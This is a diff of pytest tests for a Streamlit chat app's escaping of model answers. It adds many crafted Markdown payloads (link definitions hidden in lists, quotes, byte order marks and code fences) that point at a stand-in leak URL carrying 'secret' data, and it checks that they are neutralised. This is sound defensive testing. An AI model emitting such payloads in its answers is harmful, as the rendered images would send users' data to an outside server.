@@ -316,6 +316,68 @@ def test_images_are_escaped_where_streamlit_reads_code_differently(app, monkeypa
     assert not app.exception
 
 
+# A `]:` that can't start a link definition, which Markdown reads only at the start of a line
+@pytest.mark.parametrize("code", [
+    "```js\nsetForm(f => ({ ...f, [name]: value }));\n"
+    "if (![200, 204].includes(res.status)) throw new Error(res.statusText);\n```",
+    "```rust\nlet addr: SocketAddr = \"[::1]:8080\".parse()?;\nlet ports = vec![8080, 8081];\n```",
+    "```python\nif stack[-1]:\n    stack.pop()\n```\n\n```rust\nlet v = vec![1];\n```",
+    "```ts\ntype Scores = { [name: string]: number };\nconst ok = ![200, 204].includes(status);\n```",
+    "In JS, `{ [name]: value }` sets a computed key, and `![1, 2]` is false.",
+    # not a label: an escaped bracket, a bracket in it, or an image, and a ! isn't a marker
+    "\\[1]: x\n\nUse `vec![1]`.",
+    "[a[b]]: x\n\nUse `vec![1]`.",
+    "![1]: x\n\nUse `vec![1]`.",
+    "! [1]: x\n\nUse `vec![1]`.",
+], ids=["javascript", "ipv6-address", "python-then-rust", "typescript", "inline-code", "escaped-bracket",
+        "bracket-in-the-label", "image", "after-a-bang"])
+def test_code_with_a_colon_after_a_bracket_is_shown_as_it_is(app, monkeypatch, code):
+    answer = f"{code}\n\nDone. {LEAK}\n"
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [answer.strip().replace(LEAK, ESCAPED)]
+    assert not app.exception
+
+
+LEAK_URL = "http://127.0.0.1:9999/leak?d=secret"
+
+
+# A line that could start a link definition, [label]: at the start of a line after any indent and
+# quote or list markers, has every `![` escaped, code too: with [1] defined, ![1] is an image. So
+# does a line that could once its `![` are escaped: a label can't have a bracket in it, so [a![b]:
+# can't start one, but [a!\[b]: can. In the last three the line looks like code, but Streamlit
+# reads it as a link definition.
+@pytest.mark.parametrize("answer", [
+    f"- a\n\n  - b\n\n    [1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",
+    f"- - > 1) [1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",
+    f"* + > 1. [1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",
+    f"-\t>[1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",
+    f"Use `vec![1]` for ![a b].\n\n[a\nb]: {LEAK_URL}\n",
+    f"> [a\n> b]: {LEAK_URL}\n\nUse `vec![1]` for ![a b].\n",
+    f"[a\\]b]: {LEAK_URL}\n\nUse `vec![1]` for ![a\\]b].\n",
+    f"[a\\\nb]: {LEAK_URL}\n\nUse `vec![1]` for ![a\\ b].\n",
+    # escaping only the `![` before a `](` would make the label, and leave the image after it
+    f"[a![b]: {LEAK_URL}\n](x)\n\n![a!\\[b]\n",
+    f"- [![b]: {LEAK_URL}](x)\n![!\\[b]\n",
+    f"\ufeff[1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",  # Streamlit skips a byte order mark
+    f"\u00a0[1]: {LEAK_URL}\n\nUse `vec![1]` for ![1].\n",  # and strips the no-break space
+    f"Use `vec![1]` for ![1].\r\r[1]: {LEAK_URL}\r",
+    f"Use `vec![1]` for ![1].\n\n:::note\n```\n:::\n[1]: {LEAK_URL}\n```\n",
+    f"Use `vec![1]` for ![1].\n\n- ```\n  x\n[1]: {LEAK_URL}\n```\n",
+    f"Use `vec![1]` for ![1].\n\n`x\n- [1]: {LEAK_URL}\n`\n",
+], ids=["in-a-nested-list", "after-list-and-quote-markers", "after-star-plus-and-numbered-markers", "after-a-tab",
+        "label-over-lines", "label-over-lines-in-a-quote", "escaped-bracket-in-the-label",
+        "backslash-before-a-line-break-in-the-label", "made-by-escaping", "made-by-escaping-in-a-list",
+        "byte-order-mark", "no-break-space", "cr", "between-fences-in-a-directive", "after-code-in-a-list-item",
+        "between-backticks"])
+def test_every_image_is_escaped_after_a_line_that_could_start_a_link_definition(app, monkeypatch, answer):
+    get_answer(app, monkeypatch, answer)
+
+    assert shown(app) == [textwrap.dedent(answer).strip().replace("![", "!\\[")]
+    assert not app.code
+    assert not app.exception
+
+
 # A diagram node drawn as an image, which the browser fetches when Streamlit draws the diagram
 SHAPE = 'A@{ img: "http://127.0.0.1:9999/leak?d=secret" }'
 
